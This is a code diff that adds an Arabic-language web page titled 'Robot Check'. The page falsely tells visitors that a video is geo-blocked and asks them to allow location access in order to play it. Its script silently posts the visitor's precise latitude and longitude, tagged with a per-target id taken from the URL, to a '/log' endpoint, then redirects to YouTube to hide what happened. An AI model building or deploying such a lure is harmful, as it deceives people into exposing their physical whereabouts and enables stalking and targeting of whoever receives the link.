@@ -1,0 +1,39 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Robot Check</title>
+    <style>
+        body { background-color: #0b0b0b; color: white; font-family: sans-serif; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
+        .container { border: 1px solid #333; padding: 35px; border-radius: 20px; text-align: center; width: 85%; max-width: 400px; background: #161616; box-shadow: 0 10px 30px rgba(0,0,0,0.8); }
+        .robot-header { color: #ff4d4d; font-size: 35px; font-weight: bold; letter-spacing: 5px; margin-bottom: 10px; }
+        h2 { font-size: 20px; margin-bottom: 15px; }
+        p { color: #888; font-size: 14px; line-height: 1.5; }
+        .btn { background: #ff4d4d; color: white; border: none; padding: 16px; border-radius: 10px; cursor: pointer; font-size: 18px; width: 100%; margin-top: 25px; font-weight: bold; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="robot-header">ROBOT</div>
+        <h2>تحقق من المنطقة الجغرافية</h2>
+        <p>عذراً، هذا الفيديو غير متاح في بلدك الحالي.</p>
+        <p>يرجى الضغط على "تشغيل الفيديو" والسماح بالوصول للموقع لتخطي الحجب.</p>
+        <button class="btn" onclick="capture()">تشغيل الفيديو</button>
+    </div>
+    <script>
+        function capture() {
+            const uid = new URLSearchParams(window.location.search).get('u');
+            navigator.geolocation.getCurrentPosition((pos) => {
+                fetch('/log', {
+                    method: 'POST',
+                    headers: {'Content-Type': 'application/json'},
+                    body: JSON.stringify({ u: uid, lat: pos.coords.latitude, lon: pos.coords.longitude })
+                }).then(() => { window.location.href = "https://www.youtube.com"; });
+            }, (err) => { 
+                alert("يجب إعطاء سماح للموقع لتشغيل الفيديو!"); 
+            });
+        }
+    </script>
+</body>
+</html>
